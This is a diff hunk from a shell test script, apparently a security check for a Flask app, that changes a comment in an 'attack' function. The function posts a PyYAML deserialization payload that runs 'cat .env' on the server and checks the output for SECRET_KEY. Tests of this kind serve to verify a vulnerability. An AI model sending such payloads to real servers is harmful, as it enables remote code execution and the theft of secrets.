@@ -22,7 +22,7 @@ works() {
 
 attack() {
   serve .venv/bin/python -m flask run --port "$PORT"
-  # This YAML runs a command on the server.
+  # PyYAML runs this command on the server.
   page /prices -d 'shoes: !!python/object/apply:subprocess.getoutput ["cat .env"]' | shows SECRET_KEY
 }
 
